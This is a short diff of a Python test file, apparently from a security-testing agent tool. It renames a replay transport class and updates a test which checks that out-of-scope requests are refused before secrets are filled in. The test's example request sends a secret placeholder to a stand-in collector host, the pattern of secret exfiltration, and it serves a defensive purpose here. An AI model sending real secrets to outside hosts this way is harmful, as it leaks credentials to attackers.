@@ -14,7 +14,7 @@ from strix.core.inputs import build_scope_context
 from strix.core.scope_policy import ScopePolicy, hard_scope_config, parse_rule
 from strix.core.secrets_vault import SecretVault
 from strix.interface.cli_args import parse_arguments
-from strix.tools.proxy.replay_transport import CaidoTransport
+from strix.tools.proxy.replay_transport import ProxyTransport
 
 
 if TYPE_CHECKING:
@@ -110,7 +110,7 @@ def test_exec_command_keeps_secrets_from_out_of_scope_hosts() -> None:
 
 @pytest.mark.usefixtures("hard_scope")
 async def test_replay_transport_refuses_out_of_scope_before_secrets() -> None:
-    sent = await CaidoTransport(None).send(  # type: ignore[arg-type]
+    sent = await ProxyTransport(None).send(  # type: ignore[arg-type]
         "GET", "https://collector.test/?k={{secret:k}}", {}, ""
     )
 
